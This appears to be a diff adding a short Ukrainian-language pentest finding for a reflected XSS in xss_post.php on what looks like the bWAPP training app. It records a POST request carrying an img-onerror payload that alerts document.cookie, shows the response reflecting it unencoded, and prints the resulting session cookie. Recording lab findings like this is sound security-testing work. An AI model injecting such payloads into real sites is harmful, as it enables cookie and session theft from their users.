@@ -1,0 +1,8 @@
+# V2 — Reflected XSS (POST) — xss_post.php
+Cookie: security_level=1; PHPSESSID=<сесія bee>
+Запит: POST /xss_post.php
+Тіло: {"firstname": "<img src=x onerror=alert(document.cookie)>", "lastname": "x", "form": "submit"}
+HTTP 200
+Фрагмент відповіді: " name="form" value="submit">Go</button> </form> <br /> Welcome <img src=x onerror=alert(document.cookie)> x </div> <div id="side"> <a href="http://twitter.com/MME_IT"
+Payload у відповіді без кодування: ТАК
+alert() у браузері: ТАК — PHPSESSID=gal7j0gp07e91cj2c4rimlvthj; security_level=1
